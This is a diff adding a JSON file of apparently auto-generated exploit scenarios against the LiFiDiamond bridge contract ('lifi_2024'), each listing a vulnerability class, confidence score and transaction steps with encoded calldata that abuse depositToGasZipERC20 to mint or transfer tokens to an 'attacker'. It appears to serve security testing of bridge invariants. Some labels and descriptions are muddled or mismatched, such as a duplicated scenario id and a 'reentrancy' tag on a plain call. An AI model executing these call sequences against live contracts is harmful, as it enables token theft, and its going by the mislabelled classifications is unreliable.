@@ -1,0 +1,652 @@
+{
+  "bridge_name": "lifi_2024",
+  "scenarios": [
+    {
+      "scenario_id": "mint_authorization_bypass",
+      "target_invariant": "mint_authorization",
+      "vulnerability_class": "access_control",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "LiFiDiamond",
+          "function": "depositToGasZipERC20(address,bytes,address)",
+          "params": {
+            "callTo": "Token",
+            "callData": "0x40c10f19000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000d3c21bcecceda1000000",
+            "receiver": "attacker"
+          },
+          "description": "Exploit the depositToGasZipERC20 function to call mint on the Token contract as the LiFiDiamond contract, bypassing minter check"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the depositToGasZipERC20 function to call mint on the Token contract as the LiFiDiamond contract, bypassing minter check"
+        }
+      ]
+    },
+    {
+      "scenario_id": "deposit_swap_failure",
+      "target_invariant": "deposit_swap_success",
+      "vulnerability_class": "authorization",
+      "confidence": 0.5,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Mint tokens to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "approve(address,uint256)",
+          "params": {
+            "spender": "LiFiDiamond",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Approve LiFiDiamond to spend attacker's tokens"
+        },
+        {
+          "step": 3,
+          "chain": "destination",
+          "contract": "LiFiDiamond",
+          "function": "depositToGasZipERC20(address,bytes,address)",
+          "params": {
+            "callTo": "attacker",
+            "callData": "0xa9059cbb000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000d3c21bcecceda1000000",
+            "receiver": "attacker"
+          },
+          "description": "Attempt to deposit tokens with a failing swap call"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Mint tokens to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Approve LiFiDiamond to spend attacker's tokens"
+        },
+        {
+          "waypoint_id": "w3",
+          "after_step": 3,
+          "predicate": "step_3_executed",
+          "description": "Attempt to deposit tokens with a failing swap call"
+        }
+      ]
+    },
+    {
+      "scenario_id": "mint_amount_negative_exploit",
+      "target_invariant": "mint_amount_non_negative",
+      "vulnerability_class": "integer_underflow",
+      "confidence": 0.5,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "115792089237316195423570985008687907853269984665640564039457584007913129639935"
+          },
+          "description": "Attempt to mint a large amount of tokens to the attacker's address, potentially causing an overflow"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Attempt to mint a large amount of tokens to the attacker's address, potentially causing an overflow"
+        }
+      ]
+    },
+    {
+      "scenario_id": "deposit_token_zero_exploit",
+      "target_invariant": "deposit_token_non_zero",
+      "vulnerability_class": "invalid_token_address",
+      "confidence": 0.8,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "LiFiDiamond",
+          "function": "depositToGasZipERC20(address,bytes,address)",
+          "params": {
+            "callTo": "Token",
+            "callData": "0x23b872dd000000000000000000000000000000000000000000000000000000000000ab01000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000d3c21bcecceda1000000",
+            "receiver": "attacker"
+          },
+          "description": "Exploiting the missing token address validation to transfer tokens from the approved address to attacker"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploiting the missing token address validation to transfer tokens from the approved address to attacker"
+        }
+      ]
+    },
+    {
+      "scenario_id": "mint_to_zero_address",
+      "target_invariant": "mint_receiver_non_zero",
+      "vulnerability_class": "invalid_address",
+      "confidence": 0.5,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "LiFiDiamond",
+          "function": "depositToGasZipERC20(address,bytes,address)",
+          "params": {
+            "callTo": "Token",
+            "callData": "0x40c10f19000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000d3c21bcecceda1000000",
+            "receiver": "attacker"
+          },
+          "description": "Exploit the lack of receiver address validation in mint function"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the lack of receiver address validation in mint function"
+        }
+      ]
+    },
+    {
+      "scenario_id": "empty_deposit_data_exploit",
+      "target_invariant": "deposit_data_non_empty",
+      "vulnerability_class": "empty_data_validation",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "LiFiDiamond",
+          "function": "depositToGasZipERC20(address,bytes,address)",
+          "params": {
+            "callTo": "Token",
+            "callData": "0xa9059cbb000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000d3c21bcecceda1000000",
+            "receiver": "attacker"
+          },
+          "description": "Exploits empty data validation by calling transfer with empty data to steal tokens"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploits empty data validation by calling transfer with empty data to steal tokens"
+        }
+      ]
+    },
+    {
+      "scenario_id": "lifi_diamond_replay_attack",
+      "target_invariant": "mint_unique_nonce",
+      "vulnerability_class": "replay_attack",
+      "confidence": 0.8,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Initial mint to attacker"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "approve(address,uint256)",
+          "params": {
+            "spender": "LiFiDiamond",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Approve LiFiDiamond to spend attacker's tokens"
+        },
+        {
+          "step": 3,
+          "chain": "destination",
+          "contract": "LiFiDiamond",
+          "function": "depositToGasZipERC20(address,bytes,address)",
+          "params": {
+            "callTo": "Token",
+            "callData": "0x23b872dd0000000000000000000000000000000000000000000000000000000000000001000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000d3c21bcecceda1000000",
+            "receiver": "attacker"
+          },
+          "description": "Replay the same transferFrom call to drain funds"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Initial mint to attacker"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Approve LiFiDiamond to spend attacker's tokens"
+        },
+        {
+          "waypoint_id": "w3",
+          "after_step": 3,
+          "predicate": "step_3_executed",
+          "description": "Replay the same transferFrom call to drain funds"
+        }
+      ]
+    },
+    {
+      "scenario_id": "lifi_diamond_replay_attack",
+      "target_invariant": "deposit_unique_nonce",
+      "vulnerability_class": "replay_attack",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "LiFiDiamond",
+          "function": "depositToGasZipERC20(address,bytes,address)",
+          "params": {
+            "callTo": "Token",
+            "callData": "0x23b872dd000000000000000000000000000000000000000000000000000000000000ab01000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000d3c21bcecceda1000000",
+            "receiver": "attacker"
+          },
+          "description": "Exploit the lack of nonce checking to replay the same transferFrom operation multiple times"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the lack of nonce checking to replay the same transferFrom operation multiple times"
+        }
+      ]
+    },
+    {
+      "scenario_id": "mint_event_emission_bypass",
+      "target_invariant": "mint_event_emission",
+      "vulnerability_class": "event_emission_bypass",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Directly mint tokens to attacker without proper event emission"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Directly mint tokens to attacker without proper event emission"
+        }
+      ]
+    },
+    {
+      "scenario_id": "lifi_diamond_deposit_event_manipulation",
+      "target_invariant": "deposit_event_emission",
+      "vulnerability_class": "event_log_manipulation",
+      "confidence": 0.8,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "transfer(address,uint256)",
+          "params": {
+            "to": "LiFiDiamond",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Transfer tokens to LiFiDiamond to prepare for exploit"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "LiFiDiamond",
+          "function": "depositToGasZipERC20(address,bytes,address)",
+          "params": {
+            "callTo": "Token",
+            "callData": "0xa9059cbb000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000d3c21bcecceda1000000",
+            "receiver": "attacker"
+          },
+          "description": "Exploit by calling Token.transfer through depositToGasZipERC20 without proper event emission"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Transfer tokens to LiFiDiamond to prepare for exploit"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Exploit by calling Token.transfer through depositToGasZipERC20 without proper event emission"
+        }
+      ]
+    },
+    {
+      "scenario_id": "mint_balance_manipulation",
+      "target_invariant": "mint_balance_update",
+      "vulnerability_class": "reentrancy",
+      "confidence": 0.8,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Mint tokens to attacker address"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "transfer(address,uint256)",
+          "params": {
+            "to": "LiFiDiamond",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Transfer tokens to LiFiDiamond contract"
+        },
+        {
+          "step": 3,
+          "chain": "destination",
+          "contract": "LiFiDiamond",
+          "function": "depositToGasZipERC20(address,bytes,address)",
+          "params": {
+            "callTo": "Token",
+            "callData": "0x40c10f19000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000d3c21bcecceda1000000",
+            "receiver": "attacker"
+          },
+          "description": "Reentrant call to mint more tokens while deposit is in progress"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Mint tokens to attacker address"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Transfer tokens to LiFiDiamond contract"
+        },
+        {
+          "waypoint_id": "w3",
+          "after_step": 3,
+          "predicate": "step_3_executed",
+          "description": "Reentrant call to mint more tokens while deposit is in progress"
+        }
+      ]
+    },
+    {
+      "scenario_id": "LiFiDiamond_deposit_token_transfer_bypass",
+      "target_invariant": "deposit_token_transfer",
+      "vulnerability_class": "missing_token_transfer_validation",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "approve(address,uint256)",
+          "params": {
+            "spender": "LiFiDiamond",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Attacker approves LiFiDiamond to spend their tokens"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "LiFiDiamond",
+          "function": "depositToGasZipERC20(address,bytes,address)",
+          "params": {
+            "callTo": "Token",
+            "callData": "0x23b872dd0000000000000000000000000000000000000000000000000000000000000001000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000d3c21bcecceda1000000",
+            "receiver": "attacker"
+          },
+          "description": "Attacker calls depositToGasZipERC20 with a transferFrom call that moves tokens to themselves without actually depositing to the bridge"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Attacker approves LiFiDiamond to spend their tokens"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Attacker calls depositToGasZipERC20 with a transferFrom call that moves tokens to themselves without actually depositing to the bridge"
+        }
+      ]
+    },
+    {
+      "scenario_id": "mint_total_supply_bypass",
+      "target_invariant": "mint_total_supply_update",
+      "vulnerability_class": "incorrect_total_supply_update",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Attacker mints tokens without proper totalSupply update"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "transfer(address,uint256)",
+          "params": {
+            "to": "0x000000000000000000000000000000000000Ab01",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Attacker transfers minted tokens to another address"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Attacker mints tokens without proper totalSupply update"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Attacker transfers minted tokens to another address"
+        }
+      ]
+    },
+    {
+      "scenario_id": "lifi_diamond_zero_gas_zip_exploit",
+      "target_invariant": "deposit_gas_zip_non_zero",
+      "vulnerability_class": "missing_validation",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "approve(address,uint256)",
+          "params": {
+            "spender": "LiFiDiamond",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Attacker approves LiFiDiamond to spend their tokens"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "LiFiDiamond",
+          "function": "depositToGasZipERC20(address,bytes,address)",
+          "params": {
+            "callTo": "0x0000000000000000000000000000000000000000",
+            "callData": "0x23b872dd0000000000000000000000000000000000000000000000000000000000000001000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000d3c21bcecceda1000000",
+            "receiver": "attacker"
+          },
+          "description": "Exploits missing validation by calling transferFrom with zero address as callTo"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Attacker approves LiFiDiamond to spend their tokens"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Exploits missing validation by calling transferFrom with zero address as callTo"
+        }
+      ]
+    },
+    {
+      "scenario_id": "mint_exploit",
+      "target_invariant": "mint_pausable",
+      "vulnerability_class": "unauthorized_mint",
+      "confidence": 0.5,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "mint(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Exploit the lack of minting pause check to mint tokens to the attacker's address"
+        },
+        {
+          "step": 2,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "transfer(address,uint256)",
+          "params": {
+            "to": "attacker",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Transfer the minted tokens to the attacker's address"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Exploit the lack of minting pause check to mint tokens to the attacker's address"
+        },
+        {
+          "waypoint_id": "w2",
+          "after_step": 2,
+          "predicate": "step_2_executed",
+          "description": "Transfer the minted tokens to the attacker's address"
+        }
+      ]
+    },
+    {
+      "scenario_id": "direct_transfer_exploit",
+      "target_invariant": "deposit_pausable",
+      "vulnerability_class": "missing_access_control",
+      "confidence": 0.9,
+      "retrieved_exploits": [],
+      "actions": [
+        {
+          "step": 1,
+          "chain": "destination",
+          "contract": "Token",
+          "function": "transferFrom(address,address,uint256)",
+          "params": {
+            "from": "0x000000000000000000000000000000000000Ab01",
+            "to": "attacker",
+            "amount": "1000000000000000000000000"
+          },
+          "description": "Directly transfer tokens from the approved address to attacker"
+        }
+      ],
+      "waypoints": [
+        {
+          "waypoint_id": "w1",
+          "after_step": 1,
+          "predicate": "step_1_executed",
+          "description": "Directly transfer tokens from the approved address to attacker"
+        }
+      ]
+    }
+  ]
+}
